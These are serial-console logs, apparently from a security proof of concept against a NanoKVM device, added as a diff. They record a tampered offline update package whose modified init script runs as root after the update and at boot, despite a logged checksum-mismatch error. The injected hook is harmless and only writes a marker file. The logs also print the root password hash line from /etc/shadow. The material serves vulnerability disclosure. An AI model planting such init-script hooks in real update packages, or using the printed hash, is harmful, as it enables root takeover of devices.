@@ -1,0 +1,101 @@
+### serial console: NanoKVM-Server log lines
+612:[2026-12-28 11:29:09.995] [info] [logger.go:50] logger set success
+613:[2026-12-28 11:29:10.597] [info] [runtime_intent.go:375] PicoClaw disabled runtime intent kept runtime stopped
+614:[2026-12-28 11:29:10.637] [info] [runtime_intent.go:224] PicoClaw runtime restore skipped because desired_running is false
+798:[2026-12-28 11:29:39.851] [info] [login.go:65] user logged in: admin
+802:[2026-12-28 11:29:42.577] [error] [update_offline.go:95] failed to verify install package: sha256 checksum mismatch
+
+### serial console: [B12] boot facts
+66:[    0.000000] Linux version 6.12.117+deb13-riscv64 (debian-kernel@lists.debian.org) (riscv64-linux-gnu-gcc-14 (Debian 14.2.0-19) 14.2.0, GNU ld (GNU Binutils for Debian) 2.44) #1 SMP Debian 6.12.117-1 (2026-11-12)
+297:[B12] Copy no-video library into this snapshot guest for S95nanokvm
+299:[B12] switch_root /sbin/init
+304:INIT: Entering runlevel: 3
+574:SSH does not start
+583:[B12] PoC reporter
+584:071a65e00fdd8ae99706f14b9f28a029788ff2e3ecd24e5887c9412ba2f46859  /usr/sbin/init
+585:4cb640d0ff8e02eeddffd49f64652c9f69e895d2c343254231888036071f6e29  /bin/busybox
+586:0086ecb32a45ae35c6f9ef197beb1da0b59d25ca6d1b9122169ac75b139d004f  /kvmapp/kvm_system/kvm_system
+589:kvm- login: oled not exist
+615:81685c41c8ed89a322783244e43d4a1ef5c2de8fc9d6be79fe6421fc9099cdf6  /kvmapp/server/NanoKVM-Server
+618:81685c41c8ed89a322783244e43d4a1ef5c2de8fc9d6be79fe6421fc9099cdf6  /tmp/server/NanoKVM-Server
+619:f3657dc264d5c4bc823c40168bdc82548b3a639f0db235cb24e5adce60fc1597  /tmp/server/dl_lib/libkvm.so
+620:f3657dc264d5c4bc823c40168bdc82548b3a639f0db235cb24e5adce60fc1597  /b12/video/libkvm.so
+626:[B12] WEB_READY
+627:[B12] STATE_BEGIN
+632:NanoKVM-Server pid=623 exe=/tmp/server/NanoKVM-Server uid=0
+741:tcp   LISTEN 0      4096                               *:80               *:*    users:(("NanoKVM-Server",pid=623,fd=3))
+922:NanoKVM-Server pid=748 exe=/tmp/server/NanoKVM-Server uid=0
+923:81685c41c8ed89a322783244e43d4a1ef5c2de8fc9d6be79fe6421fc9099cdf6  /tmp/server/NanoKVM-Server
+924:81685c41c8ed89a322783244e43d4a1ef5c2de8fc9d6be79fe6421fc9099cdf6  /kvmapp/server/NanoKVM-Server
+925:f3657dc264d5c4bc823c40168bdc82548b3a639f0db235cb24e5adce60fc1597  /kvmapp/server/dl_lib/libkvm.so
+
+### serial console: [B12] SYSTEM_ACCOUNT block
+[B12] SYSTEM_ACCOUNT_BEGIN
+shadow root line (after first boot, before the PoC): root:$5$VLrvc0P0Ij$2zRW0Gem1fcp1y6nu7/8TmnLkv/Z.Y4l10rww/cIQbB:::::::
+-rw-------    1 root     root           250 Nov 25 07:17 /etc/shadow
+total 28
+drwxr-xr-x    2 root     root          4096 Dec 28 11:29 .
+drwxr-xr-x   18 root     root          4096 Dec 28 11:29 ..
+-rw-------    1 root     root            89 Dec 28 11:29 .picoclaw_internal_token
+-rw-r--r--    1 root     root             0 Dec 28 11:29 frame_detact
+-rw-r--r--    1 root     root             3 Dec 28 11:29 hdmi_version
+-rw-r--r--    1 root     root             5 Dec 28 11:29 hw
+-rw-r--r--    1 root     root           402 Dec 28 11:29 server.yaml
+-rw-r--r--    1 root     root             0 Dec 17 07:19 ssh_stop
+-rwxr-xr-x    1 root     root          2430 Dec 28 11:29 update-nanokvm.py
+[B12] SYSTEM_ACCOUNT_END
+
+### serial console: [B12] AFTER_UPDATE block
+[B12] AFTER_UPDATE_BEGIN
+PoC hook executed: 2026-12-28T11:29:53Z
+uid=0(root) gid=0(root)
+marker written by uid 0 from /kvmapp/system/init.d/S95nanokvm
+installed version file: 9.9.9
+#!/bin/sh
+# --- B12-24 PoC hook: attacker-added lines inserted after the shebang of the update package's
+# S95nanokvm (the only modification compared with the vendor /kvmapp tree) ---
+# Executed as root: NanoKVM-Server (uid 0) runs "/kvmapp/system/init.d/S95nanokvm restart" after an
+# offline update; init (rcS) runs the same script at every boot.
+( echo "PoC hook executed: $(date -u +%FT%TZ)"; id; echo "marker written by uid $(id -u) from $0" ) > /tmp/poc-update-hook.txt 2>&1
+# --- end PoC hook ---
+# nanokvm Rev3.1
+/root/.kvmcache:
+
+/root/old:
+kvm         kvm_system  picoclaw    server      system      version
+-rwxr-xr-x    1 root     root             6 Dec 28 11:29 /kvmapp/version
+-rwxr-xr-x    1 root     root             6 Nov 10 02:27 /root/old/version
+PID   USER     COMMAND
+    1 root     init [3]
+    2 root     [kthreadd]
+   21 root     [cpuhp/0]
+   23 root     [kdevtmpfs]
+   25 root     [kauditd]
+   26 root     [khungtaskd]
+   31 root     [ksmd]
+   32 root     [khugepaged]
+  136 root     [hwrng]
+  289 root     /sbin/syslogd -n
+  302 root     /sbin/klogd -n
+  337 root     [file-storage]
+  342 root     /sbin/udevd -d
+  494 root     /usr/sbin/haveged -w 1024 -r 0
+  495 root     /usr/sbin/haveged -w 1024 -r 0
+  507 dbus     dbus-daemon --system
+  524 root     udhcpc -i eth0 -t 10 -T 1 -A 5 -b -p /run/udhcpc.eth0.pid
+  528 root     udhcpd -S /etc/udhcpd.usb0.conf
+  553 root     /usr/sbin/ntpd -g -p /var/run/ntpd.pid
+  559 avahi    avahi-daemon: running [kvm-.local]
+  564 nobody   ssdpd
+  624 root     /sbin/getty -L console 0 vt100 -l /etc/console_handler.sh
+  626 root     /b12/busybox sh /b12/report
+  748 root     /tmp/server/NanoKVM-Server
+  770 root     /sbin/getty -L ttyGS0 0 vt100 -l /etc/ttyGS0_handler.sh
+  776 root     /b12/busybox ps
+NanoKVM-Server pid=748 exe=/tmp/server/NanoKVM-Server uid=0
+81685c41c8ed89a322783244e43d4a1ef5c2de8fc9d6be79fe6421fc9099cdf6  /tmp/server/NanoKVM-Server
+81685c41c8ed89a322783244e43d4a1ef5c2de8fc9d6be79fe6421fc9099cdf6  /kvmapp/server/NanoKVM-Server
+f3657dc264d5c4bc823c40168bdc82548b3a639f0db235cb24e5adce60fc1597  /kvmapp/server/dl_lib/libkvm.so
+/kvmapp/system/init.d/S95nanokvm:3
+grep: /tmp/server/system/init.d/S95nanokvm: No such file or directory
+[B12] AFTER_UPDATE_END
